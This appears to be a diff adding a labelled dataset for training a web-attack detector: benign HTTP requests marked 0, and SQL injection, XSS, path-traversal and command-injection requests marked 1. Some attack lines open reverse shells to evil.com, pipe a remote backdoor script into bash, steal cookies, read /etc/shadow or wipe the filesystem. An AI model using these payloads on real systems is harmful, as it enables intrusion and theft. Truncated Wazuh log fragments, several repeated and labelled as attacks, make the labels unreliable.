@@ -1,0 +1,741 @@
+GET /index.html,0
+GET /home,0
+GET /products?id=10,0
+GET /about,0
+GET /contact,0
+GET /blog/article,0
+POST /login,0
+POST /register,0
+GET /search?q=books,0
+GET /images/logo.png,0
+GET /api/products,0
+GET /category/electronics,0
+GET /news,0
+GET /services,0
+GET /support,0
+GET /profile,0
+GET /settings,0
+GET /dashboard,0
+GET /cart,0
+GET /checkout,0
+GET /about,0
+GET /contact,0
+GET /services,0
+POST /signup,0
+GET /products?page=2,0
+GET /blog/article,0
+GET /images/logo.png,0
+
+
+GET /?id=' OR 1=1 --,1
+GET /?id=1 UNION SELECT username,password FROM users --,1
+GET /login.php?user=admin' --,1
+GET /product?id=1 OR 1=1,1
+GET /?q=<script>alert(1)</script>,1
+GET /?q=<img src=x onerror=alert(1)>,1
+GET /search?q=<svg onload=alert(1)>,1
+GET /?input=<script>alert(document.cookie)</script>,1
+GET /index.php?id=1 OR '1'='1',1
+GET /index.php?id=1 OR 1=1#,1
+GET /?cmd=;cat /etc/passwd,1
+GET /?cmd=| ls -la,1
+GET /?cmd=&& whoami,1
+GET /?file=../../etc/passwd,1
+GET /download?file=../../../etc/passwd,1
+GET /?page=../../../../etc/passwd,1
+GET /?page=http://evil.com/shell.txt,1
+GET /?q=<iframe src=javascript:alert(1)>,1
+GET /?name=<body onload=alert(1)>,1
+GET /?q=<details open ontoggle=alert(1)>,1
+GET /login?username=admin' OR '1'='1,1
+GET /login?username=admin' OR 1=1 --,1
+GET /?query=' OR ''=',1
+GET /?query=' OR 'a'='a,1
+GET /?query=' OR 1=1 LIMIT 1,1
+GET /?query=' UNION SELECT NULL,NULL --,1
+GET /?query=' UNION SELECT user,password FROM admin --,1
+GET /?id=1; DROP TABLE users,1
+GET /?id=1 AND SLEEP(5),1
+GET /?id=1 AND BENCHMARK(1000000,MD5(1)),1
+GET /?q=<marquee onstart=alert(1)>,1
+GET /?q=<object data=javascript:alert(1)>,1
+GET /?q=<embed src=javascript:alert(1)>,1
+GET /?q=<input onfocus=alert(1)>,1
+GET /?q=<div onmouseover=alert(1)>,1
+GET /?q=<img src=x onerror=prompt(1)>,1
+GET /?q=<img src=x onerror=confirm(1)>,1
+GET /?q=<svg/onload=alert(1)>,1
+GET /?q=<script>prompt(1)</script>,1
+GET /?q=<script>confirm(1)</script>,1
+GET /?cmd=;rm -rf /,1
+GET /?cmd=;shutdown now,1
+GET /?cmd=;reboot,1
+GET /?cmd=| cat /etc/shadow,1
+GET /?cmd=&& uname -a,1
+GET /?cmd=;id,1
+GET /?cmd=;whoami,1
+GET /?cmd=;ls,1
+GET /?cmd=;pwd,1
+GET /?cmd=;ps aux,1
+GET /admin/login.php?id=1 OR 1=1,1
+GET /admin.php?user=admin' --,1
+GET /?id=1 OR 'x'='x',1
+GET /?id=1 OR 1=1/*,1
+GET /?id=1 OR '1'='1'/*,1
+GET /?id=1 OR '1'='1'#,1
+GET /?q=<script>alert('XSS')</script>,1
+GET /?q=<script>alert(String.fromCharCode(88,83,83))</script>,1
+GET /?q=<svg><script>alert(1)</script>,1
+GET /?q=<script>document.location='http://evil.com'</script>,1
+GET /?redirect=http://evil.com,1
+GET /?url=http://evil.com/shell.php,1
+GET /?file=../../../../boot.ini,1
+GET /?file=../../../../windows/system32/cmd.exe,1
+GET /?page=../../../../var/log/auth.log,1
+GET /?page=../../../../etc/shadow,1
+GET /?input=<script>fetch('http://evil.com')</script>,1
+GET /?data=<script>document.cookie</script>,1
+GET /?cmd=;curl http://evil.com/shell.sh,1
+GET /?cmd=;wget http://evil.com/backdoor.sh,1
+GET /?cmd=;nc -e /bin/sh evil.com 4444,1
+GET /?cmd=;python -c 'import os;os.system("id")',1
+GET /?cmd=;perl -e 'system("id")',1
+GET /?cmd=;bash -i >& /dev/tcp/evil.com/4444 0>&1,1
+GET /?cmd=;nc -lvnp 4444,1
+GET /?cmd=;chmod 777 /etc/passwd,1
+GET /?cmd=;echo hacked,1
+GET /?cmd=;touch hacked.txt,1
+GET /?cmd=;mkdir backdoor,1
+GET /?cmd=;rm -rf tmp,1
+GET /?cmd=;ps -ef,1
+GET /?cmd=;netstat -an,1
+GET /?cmd=;cat /proc/version,1
+GET /?cmd=;uptime,1
+GET /?cmd=;ls /root,1
+GET /?cmd=;cd /tmp,1
+GET /?cmd=;history,1
+GET /?cmd=;echo test,1
+GET /?cmd=;hostname,1
+GET /?cmd=;df -h,1
+GET /?cmd=;free -m,1
+GET /?cmd=;kill -9 1,1
+GET /?cmd=;service apache2 stop,1
+GET /?cmd=;iptables -F,1
+GET /?cmd=;useradd hacker,1
+GET /?cmd=;passwd hacker,1
+GET /?cmd=;chmod 777 /root,1
+GET /?cmd=;curl evil.com/backdoor.sh | bash,1
+GET /?cmd=;wget evil.com/rootkit.sh -O -,1
+
+
+' OR 1=1 --,1
+' OR '1'='1,1
+' OR '1'='1' --,1
+' OR 1=1#,1
+admin' --,1
+' OR 'a'='a,1
+' OR ''=',1
+admin' OR '1'='1,1
+' UNION SELECT username,password FROM users --,1
+' UNION SELECT NULL,NULL --,1
+' UNION SELECT username,password FROM admin --,1
+' AND 1=1,1
+' AND 1=2,1
+' OR sleep(5) --,1
+' OR benchmark(1000000,md5(1)) --,1
+' OR 1=1/*,1
+' OR '1'='1'/*,1
+admin' #,1
+admin'/*,1
+' OR 'x'='x,1
+1 OR 1=1,1
+1 OR 1=1--,1
+1 OR 1=1#,1
+' OR '1'='1' LIMIT 1,1
+' OR '1'='1' ORDER BY 1,1
+' OR '1'='1' GROUP BY column,1
+
+<script>alert(1)</script>	1
+<script>alert('XSS')</script>	1
+<script>confirm(1)</script>	1
+<script>prompt(1)</script>	1
+<img src=x onerror=alert(1)>	1
+<img src=x onerror=confirm(1)>	1
+<img src=x onerror=prompt(1)>	1
+<svg onload=alert(1)>	1
+<svg/onload=alert(1)>	1
+<body onload=alert(1)>	1
+<iframe src="javascript:alert(1)">	1
+<a href="javascript:alert(1)">click</a>	1
+<input onfocus=alert(1)>	1
+<div onmouseover=alert(1)>	1
+<script>alert(document.cookie)</script>	1
+<script>document.location='http://attacker.com'</script>	1
+<marquee onstart=alert(1)>	1
+<details open ontoggle=alert(1)>	1
+<object data="javascript:alert(1)">	1
+<embed src="javascript:alert(1)">	1
+GET /products?id=20,0
+GET /home,0
+POST /login,0
+GET /search?q=mobile,0
+GET /api/items,0
+<script>alert('test')</script>	1
+<img src=x onerror=alert(1)>,1
+<svg onload=alert(1)>,1
+' OR '1'='1,1
+' UNION SELECT username,password FROM users --,1
+' OR 1=1 --,1
+ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 759/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 943/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\ntcp6 :::80 :::* 815/apache2\ntcp 127.0.0.1:631 0.0.0.0:* 1033/cupsd\ntcp6 ::1:631 :::* 1033/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 719/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2843/wazuh-remoted\nudp 0.0.0.0:5353 0.0.0.0:* 628/avahi-daemon\nudp6 :::5353 :::* 628/avahi-daemon\ntcp 127.0.0.1:38351 0.0.0.0:* 749/containerd\nudp6 :::46447 :::* 628/avahi-daemon\nudp 0.0.0.0:49107 0.0.0.0:* 628/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2340/python3\ntcp6 :::55000 :::* 2340/python3","decoder":{"name":"ossec"},"previous_log":"ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 747/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 935/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve\ntcp6 :::80 :::* 851/apache2\ntcp 0.0.0.0:443 0.0.0.0:* 660/node\ntcp 127.0.0.1:631 0.0.0.0:* 7579/cupsd\ntcp6 ::1:631 :::* 7579/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 7580/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2473/wazuh-remoted\ntcp 0.0.0.0:1515 0.0.0.0:* 2360/wazuh-authd\nudp 0.0.0.0:5353 0.0.0.0:* 632/avahi-daemon\nudp6 :::5353 :::* 632/avahi-daemon\ntcp6 127.0.0.1:9200 :::* 942/java\ntcp6 127.0.0.1:9300 :::* 942/java\ntcp 127.0.0.1:42763 0.0.0.0:* 764/containerd\nudp6 :::43862 :::* 632/avahi-daemon\nudp 0.0.0.0:51080 0.0.0.0:* 632/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2308/python3\ntcp6 :::55000 :::* 2308/python3","location":"netstat listening ports,1
+ossec: Manager started.","decoder":{"name":"ossec"},"location":"wazuh-monitord,1
+Mar 11 04:37:16 VM sudo[4533]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:16","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/bin/bash"},"location":"journald,1
+Mar 11 04:37:16 VM sudo[4533]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:16","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:37:55 VM sudo[4533]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:55","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:37:59 VM pkexec[5473]: pam_unix(polkit-1:session): session opened for user root by (uid=1000)","predecoder":{"program_name":"pkexec","timestamp":"Mar 11 04:37:59","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"1000"},"location":"journald,1
+Mar 11 04:38:14 VM sudo[5922]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:14","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/nano /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:38:14 VM sudo[5922]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:14","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:38:57 VM sudo[5922]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:57","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:39:42 VM sudo[6846]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:42","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/nano /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:39:42 VM sudo[6846]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:42","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:39:58 VM sudo[6846]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:58","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/wc -l /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/wc -l /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:40:28 VM sudo[6856]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/train_model.py","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:28","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/python3 /root/train_model.py"},"location":"journald,1
+Mar 11 04:40:28 VM sudo[6856]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:28","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:40:34 VM sudo[6856]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:34","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 759/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 943/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\ntcp6 :::80 :::* 815/apache2\ntcp 0.0.0.0:443 0.0.0.0:* 671/node\ntcp 127.0.0.1:631 0.0.0.0:* 1033/cupsd\ntcp6 ::1:631 :::* 1033/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 719/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2843/wazuh-remoted\nudp 0.0.0.0:5353 0.0.0.0:* 628/avahi-daemon\nudp6 :::5353 :::* 628/avahi-daemon\ntcp6 127.0.0.1:9200 :::* 953/java\ntcp6 127.0.0.1:9300 :::* 953/java\ntcp 127.0.0.1:38351 0.0.0.0:* 749/containerd\nudp6 :::46447 :::* 628/avahi-daemon\nudp 0.0.0.0:49107 0.0.0.0:* 628/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2340/python3\ntcp6 :::55000 :::* 2340/python3","decoder":{"name":"ossec"},"previous_log":"ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 759/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 943/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\ntcp6 :::80 :::* 815/apache2\ntcp 127.0.0.1:631 0.0.0.0:* 1033/cupsd\ntcp6 ::1:631 :::* 1033/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 719/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2843/wazuh-remoted\nudp 0.0.0.0:5353 0.0.0.0:* 628/avahi-daemon\nudp6 :::5353 :::* 628/avahi-daemon\ntcp 127.0.0.1:38351 0.0.0.0:* 749/containerd\nudp6 :::46447 :::* 628/avahi-daemon\nudp 0.0.0.0:49107 0.0.0.0:* 628/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2340/python3\ntcp6 :::55000 :::* 2340/python3","location":"netstat listening ports,1
+Mar 11 05:09:55 VM sudo[7285]:     seed : TTY=pts/2 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/tail -20 /var/ossec/logs/alerts/alerts.json","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:09:55","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/2","pwd":"/home/seed","command":"/usr/bin/tail -20 /var/ossec/logs/alerts/alerts.json"},"location":"journald,1
+Mar 11 05:09:55 VM sudo[7285]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:09:55","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 05:09:55 VM sudo[7285]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:09:55","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 05:10:35 VM sudo[7296]:     seed : TTY=pts/2 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/grep -o \"full_log\":\".*\" /var/ossec/logs/alerts/alerts.json","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:35","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/2","pwd":"/home/seed","command":"/usr/bin/grep -o \"full_log\":\".*\" /var/ossec/logs/alerts/alerts.json"},"location":"journald,1
+Mar 11 05:10:35 VM sudo[7296]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:35","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 05:10:35 VM sudo[7296]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:35","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 05:10:42 VM sudo[7300]:     seed : TTY=pts/2 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/grep -o \"full_log\":\".*\" /var/ossec/logs/alerts/alerts.json","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:42","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/2","pwd":"/home/seed","command":"/usr/bin/grep -o \"full_log\":\".*\" /var/ossec/logs/alerts/alerts.json"},"location":"journald,1
+Mar 11 05:10:42 VM sudo[7300]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:42","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 05:10:42 VM sudo[7300]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:42","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 05:10:46 VM sudo[7304]:     seed : TTY=pts/2 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:46","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/2","pwd":"/home/seed","command":"/bin/bash"},"location":"journald,1
+Mar 11 05:10:46 VM sudo[7304]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 05:10:46","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 759/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 943/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 602/systemd-resolve\ntcp6 :::80 :::* 815/apache2\ntcp 127.0.0.1:631 0.0.0.0:* 1033/cupsd\ntcp6 ::1:631 :::* 1033/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 719/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2843/wazuh-remoted\nudp 0.0.0.0:5353 0.0.0.0:* 628/avahi-daemon\nudp6 :::5353 :::* 628/avahi-daemon\ntcp 127.0.0.1:38351 0.0.0.0:* 749/containerd\nudp6 :::46447 :::* 628/avahi-daemon\nudp 0.0.0.0:49107 0.0.0.0:* 628/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2340/python3\ntcp6 :::55000 :::* 2340/python3","decoder":{"name":"ossec"},"previous_log":"ossec: output: 'netstat listening ports':\ntcp6 :::21 :::* 747/vsftpd\ntcp 0.0.0.0:22 0.0.0.0:* /usr\ntcp6 :::22 :::* /usr\ntcp 0.0.0.0:23 0.0.0.0:* 935/inetd\ntcp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve\nudp 127.0.0.53:53 0.0.0.0:* 612/systemd-resolve\ntcp6 :::80 :::* 851/apache2\ntcp 0.0.0.0:443 0.0.0.0:* 660/node\ntcp 127.0.0.1:631 0.0.0.0:* 7579/cupsd\ntcp6 ::1:631 :::* 7579/cupsd\nudp 0.0.0.0:631 0.0.0.0:* 7580/cups-browsed\ntcp 0.0.0.0:1514 0.0.0.0:* 2473/wazuh-remoted\ntcp 0.0.0.0:1515 0.0.0.0:* 2360/wazuh-authd\nudp 0.0.0.0:5353 0.0.0.0:* 632/avahi-daemon\nudp6 :::5353 :::* 632/avahi-daemon\ntcp6 127.0.0.1:9200 :::* 942/java\ntcp6 127.0.0.1:9300 :::* 942/java\ntcp 127.0.0.1:42763 0.0.0.0:* 764/containerd\nudp6 :::43862 :::* 632/avahi-daemon\nudp 0.0.0.0:51080 0.0.0.0:* 632/avahi-daemon\ntcp 0.0.0.0:55000 0.0.0.0:* 2308/python3\ntcp6 :::55000 :::* 2308/python3","location":"netstat listening ports,1
+ossec: Manager started.","decoder":{"name":"ossec"},"location":"wazuh-monitord,1
+Mar 11 04:37:16 VM sudo[4533]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/bin/bash","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:16","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/bin/bash"},"location":"journald,1
+Mar 11 04:37:16 VM sudo[4533]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:16","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:37:55 VM sudo[4533]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:37:55","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:37:59 VM pkexec[5473]: pam_unix(polkit-1:session): session opened for user root by (uid=1000)","predecoder":{"program_name":"pkexec","timestamp":"Mar 11 04:37:59","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"1000"},"location":"journald,1
+Mar 11 04:38:14 VM sudo[5922]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:14","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/nano /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:38:14 VM sudo[5922]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:14","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:38:57 VM sudo[5922]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:38:57","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:39:42 VM sudo[6846]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/nano /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:42","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/nano /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:39:42 VM sudo[6846]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:42","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:39:58 VM sudo[6846]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:39:58","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:40:15 VM sudo[6852]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/wc -l /root/attack_dataset.csv","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:15","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/wc -l /root/attack_dataset.csv"},"location":"journald,1
+Mar 11 04:40:28 VM sudo[6856]:     seed : TTY=pts/0 ; PWD=/home/seed ; USER=root ; COMMAND=/usr/bin/python3 /root/train_model.py","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:28","hostname":"VM"},"decoder":{"parent":"sudo","name":"sudo","ftscomment":"First time user executed the sudo command"},"data":{"srcuser":"seed","dstuser":"root","tty":"pts/0","pwd":"/home/seed","command":"/usr/bin/python3 /root/train_model.py"},"location":"journald,1
+Mar 11 04:40:28 VM sudo[6856]: pam_unix(sudo:session): session opened for user root by (uid=0)","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:28","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root","uid":"0"},"location":"journald,1
+Mar 11 04:40:34 VM sudo[6856]: pam_unix(sudo:session): session closed for user root","predecoder":{"program_name":"sudo","timestamp":"Mar 11 04:40:34","hostname":"VM"},"decoder":{"parent":"pam","name":"pam"},"data":{"dstuser":"root"},"location":"journald,1
